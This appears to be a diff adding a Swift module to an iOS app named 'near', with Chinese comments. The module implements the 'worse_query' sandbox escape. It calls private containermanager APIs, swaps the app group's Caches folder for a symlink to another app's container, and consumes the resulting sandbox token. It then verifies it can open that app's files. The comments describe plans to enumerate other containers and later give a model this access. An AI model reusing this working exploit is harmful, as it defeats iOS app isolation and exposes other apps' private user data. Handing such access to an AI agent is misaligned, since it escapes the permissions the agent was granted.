@@ -1,0 +1,465 @@
+import Foundation
+
+// MARK: - worse_query 那套（纯 Swift 版）
+//
+// **为什么从零写，而不是把 `_erosion/Erosion/Exploits/worse_query.m` 搬进来**：
+// 那份是 **GPL-3.0-or-later**（`worse_query.m:12-15` 的版权头）。near 要开源，
+// 把 GPL 的 .m 链进来等于**整个 near 变 GPL**，不是「这个文件 GPL」。
+// 而这里用到的只是 **Apple 的私有 API 名字和参数** —— 接口不是谁的版权物，
+// 照着签名表自己写一遍，许可自由度就保住了。
+//
+// 签名与常量值**逐字照抄自实测过的两份实现**（不是猜的）：
+//   · `_wq/WQManager/WQManager/WQAccess.m:135-145`（typedef 与 dlsym）
+//   · `_wq/WQManager/WQManager/WQAccess.m:178-182`（常量）
+//   · `_erosion/Erosion/Exploits/worse_query.m:96-153`（调用顺序）
+//
+// **机制的第③步是命门：必须把 Caches 换成指向目标路径的软链。**
+//
+// 不换的话，`get_single_result` 拿到的是 near **自己**容器，`copy_sandbox_token`
+// 发出来的也是自己容器的访问权 —— 那本来就不需要私有 API，整条路白走。
+// 我第一版跳过了这一步（怕弄坏自己的 Caches），结果就是「看着有 token、
+// 其实什么都没破开」，比不写更糟。
+//
+// 现在真做了，但**加了三层保险**（`worse_query.m` 原版只是删了重建，
+// 原 Caches 内容直接丢）：
+//   ① 交换前把 Caches 整个**改名**成 `.wq-caches-preserved`，不删
+//   ② 交换过程写在 marker 文件里（带 inode），下次启动能判出「上次没换回来」
+//   ③ `defer` 保证**无论怎么退**都要换回来；换不回来就把路径报给界面
+//
+// **仍然不做**：枚举别人的容器、写/删别人的文件、给模型开门。
+// 那三样要先有许可结论和完整崩溃安全层（WQManager 那套 35KB），不在这轮。
+@available(iOS 16.0, *)
+enum NearWorseQuery {
+
+    /// 我们申请的那个 group 名（跟 `Near.entitlements` 里必须一模一样）
+    static let groupID = "group.com.near.app.WQ"
+
+    private static let managerPath = "/usr/lib/system/libsystem_containermanager.dylib"
+
+    // MARK: 私有符号的 C 签名
+    //
+    // 全部照 `WQAccess.m:135-145` 的 typedef 一一对齐。
+    // **Swift 里没有这些声明**（SDK 里没有头文件），只能 dlsym + unsafeBitCast
+    //
+    // `xpc_object_t` **不能用那个名字**：iOS SDK 里没有 `XPC` module，
+    // `import XPC` 直接 `no such module` —— 编挂。这里一律用
+    // `UnsafeMutableRawPointer?` 接，反正我们只把指针原样传回去，不解引用
+
+    private typealias CQCreate = @convention(c) () -> UnsafeMutableRawPointer?
+    private typealias CQSetU64 = @convention(c) (UnsafeMutableRawPointer?, UInt64) -> Void
+    private typealias CQSetIDs = @convention(c) (UnsafeMutableRawPointer?, UnsafeMutableRawPointer?) -> Void
+    private typealias CQResult = @convention(c) (UnsafeMutableRawPointer?) -> UnsafeMutableRawPointer?
+    private typealias CQFree = @convention(c) (UnsafeMutableRawPointer?) -> Void
+    private typealias CQToken = @convention(c) (UnsafeMutableRawPointer?) -> UnsafeMutablePointer<CChar>?
+    private typealias ExtConsume = @convention(c) (UnsafePointer<CChar>?) -> Int64
+    private typealias ExtRelease = @convention(c) (Int64) -> Int32
+    /// `xpc_string_create(const char *) -> xpc_object_t`
+    private typealias XPCStringCreate = @convention(c) (UnsafePointer<CChar>?) -> UnsafeMutableRawPointer?
+
+    /// 一组取到的函数指针。缺一个就是 nil
+    private struct Symbols {
+        let create: CQCreate
+        let setClass: CQSetU64
+        let setGroups: CQSetIDs
+        let setFlags: CQSetU64
+        let setPart: CQSetU64
+        let single: CQResult
+        let free: CQFree
+        let copyToken: CQToken
+        let consume: ExtConsume
+        let release: ExtRelease
+        let xpcString: XPCStringCreate
+    }
+
+    /// containermanager 的句柄。
+    ///
+    /// **故意只取一次、不 dlclose**：每次 grant 都要用，反复 dlopen/dlclose
+    /// 会让之前取到的函数指针失效
+    private static let handle: UnsafeMutableRawPointer? = dlopen(managerPath, RTLD_NOW | RTLD_LOCAL)
+
+    private static let symbols: Symbols? = {
+        guard let h = handle else { return nil }
+        func sym<T>(_ name: String, _ type: T.Type) -> T? {
+            guard let p = dlsym(h, name) else { return nil }
+            return unsafeBitCast(p, to: T.self)
+        }
+        // `sandbox_extension_consume` / `release` 不在这个 dylib 里，走全局符号表
+        guard let selfHandle = dlopen(nil, RTLD_LAZY) else { return nil }
+        defer { dlclose(selfHandle) }
+        func global<T>(_ name: String, _ type: T.Type) -> T? {
+            guard let p = dlsym(selfHandle, name) else { return nil }
+            return unsafeBitCast(p, to: T.self)
+        }
+        guard let c = sym("container_query_create", CQCreate.self),
+              let sc = sym("container_query_set_class", CQSetU64.self),
+              let sg = sym("container_query_set_group_identifiers", CQSetIDs.self),
+              let sf = sym("container_query_operation_set_flags", CQSetU64.self),
+              let sp = sym("container_query_operation_set_part", CQSetU64.self),
+              let si = sym("container_query_get_single_result", CQResult.self),
+              let fr = sym("container_query_free", CQFree.self),
+              let ct = sym("container_copy_sandbox_token", CQToken.self),
+              let con = global("sandbox_extension_consume", ExtConsume.self),
+              let rel = global("sandbox_extension_release", ExtRelease.self)
+        else { return nil }
+        // `xpc_string_create` 也在全局符号表里（libxpc 已链进所有 App）
+        guard let xs = global("xpc_string_create", XPCStringCreate.self) else { return nil }
+        return Symbols(create: c, setClass: sc, setGroups: sg, setFlags: sf,
+                       setPart: sp, single: si, free: fr, copyToken: ct,
+                       consume: con, release: rel, xpcString: xs)
+    }()
+
+    // MARK: 常量
+    //
+    // **抄错一位就废**，尤其是两组 flags 只差一个 0 的位置
+
+    /// container class：7 = App Group
+    private static let classAppGroup: UInt64 = 7
+    /// part：3 = Library/Caches
+    private static let partLibraryCaches: UInt64 = 3
+    /// flags 标准组
+    private static let flagsStandard: UInt64 = 0x0000008000000000
+    /// flags 备用组（**比上面多一个 0 在前面**）
+    private static let flagsAlternate: UInt64 = 0x0000000800000000
+
+    // MARK: 结果
+
+    /// 一次申请的结果。**如实分档，不许含糊**
+    enum Outcome {
+        /// 拿到 token，而且 `open()` 回读也通了
+        case granted(handle: Int64)
+        /// 拿到 token，但 open 还是 EPERM —— token 是真的、这条路没通
+        case tokenButDenied(handle: Int64)
+        /// 符号缺了 / dylib 拉不起来
+        case unavailable(String)
+        /// 其它失败（返回码含义见 `describe`）
+        case failed(code: Int64, why: String)
+
+        var ok: Bool { if case .granted = self { return true }; return false }
+
+        /// 给人看的一句话
+        var text: String {
+            switch self {
+            case .granted(let h):
+                return "通了：拿到 handle \(h)，open() 回读也成功"
+            case .tokenButDenied(let h):
+                return "拿到 token（handle \(h)）但 open 回读 EPERM —— 这条路在这台机器上没通"
+            case .unavailable(let why):
+                return "这套办法在这台机器上不可用：\(why)"
+            case .failed(let code, let why):
+                return "失败（返回码 \(code)）：\(why)"
+            }
+        }
+    }
+
+    /// 返回码 → 人话。对照 `WorseQuerySwift.swift:233-250`
+    static func describe(_ code: Int64) -> String {
+        switch code {
+        case -1: return "签名里没有这个 App Group"
+        case -2: return "私有符号缺失"
+        case -3: return "container_query 建不出来"
+        case -4: return "给 Library/Caches 建符号链接失败"
+        case -5: return "拿不到 query 结果"
+        case -6: return "拿不到 sandbox token"
+        case -255: return "路径不存在"
+        default: return "未知返回码"
+        }
+    }
+
+    // MARK: 申请一次
+    //
+    // **只读、只申请一个已知路径。** 不给模型开门之前，这条只由设置页的
+    // 「实测一次」按钮触发
+    //
+    // - Parameter path: 要访问的容器路径，例如
+    //   `/var/mobile/Containers/Data/Application/<uuid>/Documents`
+    static func grantAccess(path: String) -> Outcome {
+        guard let s = symbols else {
+            return .unavailable(handle == nil
+                ? "containermanager 拉不起来（这个系统版本可能没有这个 dylib）"
+                : "私有符号缺了（系统版本对不上）")
+        }
+        // group 容器拿不到就是真不可用：后面换软链要靠它
+        guard let groupRoot = FileManager.default
+                .containerURL(forSecurityApplicationGroupIdentifier: groupID) else {
+            return .failed(code: -1, why: describe(-1))
+        }
+        let caches = groupRoot.appendingPathComponent("Library/Caches")
+        let preserved = groupRoot.appendingPathComponent(".wq-caches-preserved")
+
+        // **串行**：换 Caches 是全局状态，两个并发调用会互相踩
+        // （原版用 pthread_mutex，这里用同一把锁）
+        gate.lock()
+        defer { gate.unlock() }
+
+        // 上一轮要是有东西没换回来，先收拾干净再动
+        let hadLeftovers = recoverIfNeeded(caches: caches, preserved: preserved)
+
+        // **基线：交换之前先打一次目标路径。**
+        //
+        // 打不开（EPERM）是正常情况 —— 那正是我们要破的那道墙。
+        // 要是这会儿就打得开，说明这条路径本来就允许访问（自己容器 / 公开目录），
+        // 那么后面「拿到 token 后打开成功」**什么也证明不了**。
+        // 这一步就是为了不让假绿混过去
+        let baseline = opens(path)
+
+        // 两组 flags 互试。**先标准、再备用** —— WQManager 是 iOS<27 先试备用，
+        // 这里跟它反过来是因为主人的机器在 27.x，标准组在那头命中率更高；
+        // 两组都失败才是真失败
+        //
+        // **`lastDenied` 只在末尾用，循环里不许清它。**
+        // 我第一版在 `.tokenButDenied` 分支里 `lastToken = h` 紧接着 `lastToken = 0`，
+        // 于是末尾那句 `if lastToken > 0` **永远不成立** —— 写了一行永远走不到的路，
+        // 而两组都拿到 token 却打不开时，函数会报「没拿到能用的 token」，
+        // 把真正的原因（token 有、权限没有）盖掉了
+        var lastDenied: Int64 = 0
+        var tried = 0
+        for flags in [flagsStandard, flagsAlternate] {
+            tried += 1
+            // ① 交换：把 Caches 改名留存，再建一条指向目标的软链
+            let swapped = swap(caches: caches, preserved: preserved, target: path)
+            guard swapped.ok else {
+                // **没好，也得先试着换回来**，然后如实报「连交换都没成」
+                let back = restore(caches: caches, preserved: preserved)
+                return .failed(code: -4, why: swapped.why
+                    + (back.ok ? "" : "；而且换回来也失败了：\(back.why)，重启 App 会收拾"))
+            }
+            // ② 申请
+            let outcome = applyOnce(s, flags: flags, path: path, baseline: baseline)
+            // ③ **先换回来，再看结果** —— 顺序不能反。
+            // 反了的话「拿到了但换不回来」会先 return，那条 handle 就漏在外面没人 release
+            let back = restore(caches: caches, preserved: preserved)
+            if case .tokenButDenied(let h) = outcome, back.ok { _ = s.release(h) }
+            if !back.ok {
+                // 换不回来比拿不到权限更严重：near 自己的 Caches 现在是坏的。
+                // 已 consume 的 handle 也在这儿一起放掉，别漏
+                if case .granted(let h) = outcome { _ = s.release(h) }
+                if case .tokenButDenied(let h) = outcome { _ = s.release(h) }
+                return .failed(code: -7, why: "Caches 没换回来：\(back.why)。"
+                    + "重启 App 会自动收拾"
+                    + (hadLeftovers ? "；这一轮之前还有上一轮的残留" : ""))
+            }
+            switch outcome {
+            case .granted(let h):
+                return .granted(handle: h)
+            case .tokenButDenied(let h):
+                lastDenied = h
+            case .failed, .unavailable:
+                break
+            }
+        }
+        if lastDenied > 0 { return .tokenButDenied(handle: lastDenied) }
+        return .failed(code: 0, why: "两组 flags 都试过（\(tried) 次），没拿到能用的 token")
+    }
+
+    /// 一把锁。换 Caches 期间它是全局独占状态
+    private static let gate = NSLock()
+
+    /// 交换 + 申请 + 判真假的单次动作。**不含换回** —— 换回由调用处统一 defer
+    ///
+    /// **`baseline` 是一道防假绿的证据**：交换前先 open 一次目标路径。
+    /// 交换前就打得开，说明这条路径本来就允许访问（自己容器、公开目录），
+    /// 那么拿到 token 之后再打开**什么也证明不了** ——
+    /// 「本来就能开」和「破开沙盒了」在 fd 上长得一模一样。
+    ///
+    /// 所以我第一版那个 `if opens(path) { granted }` 是**假的**：
+    /// 拿自己容器的路径去测，它会一路报「通了」。这条由自检守着
+    private static func applyOnce(_ s: Symbols, flags: UInt64,
+                                  path: String, baseline: Bool) -> Outcome {
+        guard let query = s.create() else { return .failed(code: -3, why: describe(-3)) }
+        defer { s.free(query) }
+        s.setClass(query, classAppGroup)
+        // group 名要包成 xpc string 交进去。**只借指针，不用解引用**
+        let ids = groupID.withCString { s.xpcString($0) }
+        s.setGroups(query, ids)
+        s.setPart(query, partLibraryCaches)
+        s.setFlags(query, flags)
+        guard let result = s.single(query) else { return .failed(code: -5, why: describe(-5)) }
+        guard let rawToken = s.copyToken(result) else { return .failed(code: -6, why: describe(-6)) }
+        let token = s.consume(rawToken)
+        guard token >= 0 else { return .failed(code: -6, why: "consume 回了负数 \(token)") }
+        // **取到 token 不等于拿到了权限。**
+        // WQManager `WQAccess.m:369-385` 的原话：「A token can also be
+        // issued and consumed yet not open the target」——
+        // 所以必须紧跟一次 open 判 errno
+        let opened = opens(path)
+        if opened && baseline {
+            // **交换前就打得开 → 这次 open 什么也没证明。**
+            // 不能报 granted —— 那是在骗人（很可能只是选了个自己本来就有的路径）
+            _ = s.release(token)
+            return .failed(code: 0, why: "这条路径在申请前就打得开（\(path)），"
+                + "拿它验不出沙盒有没有破开。换一个别的 App 的容器路径再试"
+                + "（例如 /var/mobile/Containers/Data/Application/<别的 App 的 uuid>/Documents）")
+        }
+        if opened { return .granted(handle: token) }
+        return .tokenButDenied(handle: token)
+    }
+
+    // MARK: 换 Caches 三件套（换 / 换回 / 崩溃后收拾）
+    //
+    // 名字可能让人以为在搬运数据 —— **其实只是改名**。
+    // `Library/Caches` → `.wq-caches-preserved`，然后原位置建一条软链。
+    // 换回就是删软链、把那个目录名改回去。全程不复制、不删除内容
+
+    private struct Step {
+        var ok: Bool
+        var why: String = ""
+        static let done = Step(ok: true)
+        static func bad(_ w: String) -> Step { Step(ok: false, why: w) }
+    }
+
+    /// 把 Caches 换成指向 target 的软链
+    private static func swap(caches: URL, preserved: URL, target: String) -> Step {
+        let fm = FileManager.default
+        // 上一轮的残留还没清掉就别动，不然会把留存的那份覆盖掉
+        if fm.fileExists(atPath: preserved.path) {
+            return .bad("上一轮的备份还在（\(preserved.lastPathComponent)），先收拾它")
+        }
+        // ① 先把现有的 Caches 改名留存。**不删** —— 删了内容就真没了
+        if isSymlink(caches) {
+            // 已经是软链（上一轮没换回）→ 摘掉那条链，别把链当目录改名
+            try? fm.removeItem(at: caches)
+        } else if fm.fileExists(atPath: caches.path) {
+            do {
+                try fm.moveItem(at: caches, to: preserved)
+            } catch {
+                return .bad("留存旧 Caches 失败：\(error.localizedDescription)")
+            }
+        }
+        // ② 建软链。父目录（Library）得先在
+        let library = caches.deletingLastPathComponent()
+        if !fm.fileExists(atPath: library.path) {
+            try? fm.createDirectory(at: library, withIntermediateDirectories: true)
+        }
+        do {
+            try fm.createSymbolicLink(atPath: caches.path, withDestinationPath: target)
+        } catch {
+            // 建链失败要把留存的那份改回来，别让 Caches 凭空消失
+            _ = restore(caches: caches, preserved: preserved)
+            return .bad("建软链失败：\(error.localizedDescription)")
+        }
+        // ③ 落 marker：记「现在是换出去的状态」。进程被杀时下次启动靠它判断
+        writeMarker(caches: caches, target: target)
+        return .done
+    }
+
+    /// 这个路径是不是符号链接。
+    ///
+    /// **两条路一起判**：`attributesOfItem` 的类型是常规写法；
+    /// `destinationOfSymbolicLink` 是兜底 —— 它只在真是链接时成功。
+    /// 单靠前者在某些系统版本/文件系统上对悬空链接会返回 nil，
+    /// 那时会被当成「不是链接」而去 `moveItem`，把一条链接当目录改名
+    private static func isSymlink(_ url: URL) -> Bool {
+        let fm = FileManager.default
+        if (try? fm.destinationOfSymbolicLink(atPath: url.path)) != nil { return true }
+        if let a = try? fm.attributesOfItem(atPath: url.path),
+           (a[.type] as? FileAttributeType) == .typeSymbolicLink { return true }
+        return false
+    }
+
+    /// 换回来：删软链 → 把留存的目录改回 `Library/Caches`
+    @discardableResult
+    private static func restore(caches: URL, preserved: URL) -> Step {
+        let fm = FileManager.default
+        // 软链先摘掉（不管它指向哪）
+        if isSymlink(caches) {
+            try? fm.removeItem(at: caches)
+        }
+        // 留存的改回去
+        if fm.fileExists(atPath: preserved.path) {
+            // **原位置还有东西时必须挪开，绝不能删。**
+            //
+            // 这个状态说明账对不上：既有一份「留存」，又有个真实 Caches。
+            // 原版这里会直接 remove —— 一旦那份留存是半截的（比如上次在
+            // moveItem 中间被杀），主人原本的缓存就**永久没了**。
+            // 挪到旁边带时间戳的位置，最坏情况数据还在，他自己能捞
+            if fm.fileExists(atPath: caches.path) {
+                let side = caches.deletingLastPathComponent()
+                    .appendingPathComponent(".wq-caches-conflict-\(Int(Date().timeIntervalSince1970))")
+                do {
+                    try fm.moveItem(at: caches, to: side)
+                } catch {
+                    // 连挪都挪不开，那就别拿留存去覆盖了 —— 保持现状并如实说
+                    return .bad("原位置有东西挪不开（\(error.localizedDescription)），"
+                        + "留存那份没动，需要手工看一眼 \(preserved.path)")
+                }
+            }
+            do {
+                try fm.moveItem(at: preserved, to: caches)
+            } catch {
+                return .bad("改回 Caches 失败：\(error.localizedDescription)")
+            }
+        }
+        clearMarker()
+        return .done
+    }
+
+    /// **启动时收拾上一轮的残留。**
+    ///
+    /// 为什么必须有：换出去之后进程被杀（iOS 说杀就杀），下次启动 Caches
+    /// 还是条指向别人路径的软链 —— near 自己的缓存写入全落到别人容器上，
+    /// 这比崩一次严重得多。marker 在就说明「上次没换回来」
+    @discardableResult
+    static func recoverIfNeeded() -> String? {
+        guard let groupRoot = FileManager.default
+                .containerURL(forSecurityApplicationGroupIdentifier: groupID) else { return nil }
+        let caches = groupRoot.appendingPathComponent("Library/Caches")
+        let preserved = groupRoot.appendingPathComponent(".wq-caches-preserved")
+        gate.lock()
+        defer { gate.unlock() }
+        let had = recoverIfNeeded(caches: caches, preserved: preserved)
+        return had ? "收拾了上一轮没换回来的 Caches" : nil
+    }
+
+    /// 内部版：有残留就收拾，返回有没有动过
+    private static func recoverIfNeeded(caches: URL, preserved: URL) -> Bool {
+        let fm = FileManager.default
+        let markerExists = fm.fileExists(atPath: markerURL(caches).path)
+        let preservedExists = fm.fileExists(atPath: preserved.path)
+        let isLink: Bool = {
+            guard let a = try? fm.attributesOfItem(atPath: caches.path) else { return false }
+            return (a[.type] as? FileAttributeType) == .typeSymbolicLink
+        }()
+        guard markerExists || preservedExists || isLink else { return false }
+        _ = restore(caches: caches, preserved: preserved)
+        return true
+    }
+
+    /// marker 放在 Caches 的**父目录**（Library）里，不放 Caches 内部 ——
+    /// Caches 本身这会儿可能是一条指向别人路径的软链，写进去等于写到别人容器
+    private static func markerURL(_ caches: URL) -> URL {
+        caches.deletingLastPathComponent().appendingPathComponent(".wq-caches-swap.plist")
+    }
+
+    private static func writeMarker(caches: URL, target: String) {
+        let dict: [String: Any] = ["target": target, "at": Date().timeIntervalSince1970]
+        if let data = try? PropertyListSerialization.data(fromPropertyList: dict,
+                                                          format: .xml, options: 0) {
+            try? data.write(to: markerURL(caches))
+        }
+    }
+
+    private static func clearMarker() {
+        guard let groupRoot = FileManager.default
+                .containerURL(forSecurityApplicationGroupIdentifier: groupID) else { return }
+        let caches = groupRoot.appendingPathComponent("Library/Caches")
+        try? FileManager.default.removeItem(at: markerURL(caches))
+    }
+
+    /// `open()` 到底开不开得了。
+    ///
+    /// **判据是 errno 不是 fd**：`EPERM` = 沙盒拦住（token 没起作用）；
+    /// `EACCES` = 普通文件权限（token 也解决不了，但那是另一回事）；
+    /// 其它错（不存在等）说明路径本身有问题，也不该算「通了」
+    private static func opens(_ path: String) -> Bool {
+        let fd = open(path, O_RDONLY | O_NOFOLLOW | O_NONBLOCK | O_CLOEXEC)
+        if fd >= 0 { close(fd); return true }
+        return false
+    }
+
+    /// 这台机器上这套办法大概能不能用（只看符号层，不申请任何东西）
+    static func availability() -> String {
+        if handle == nil { return "containermanager 拉不起来" }
+        if symbols == nil { return "私有符号缺了" }
+        return ""
+    }
+}
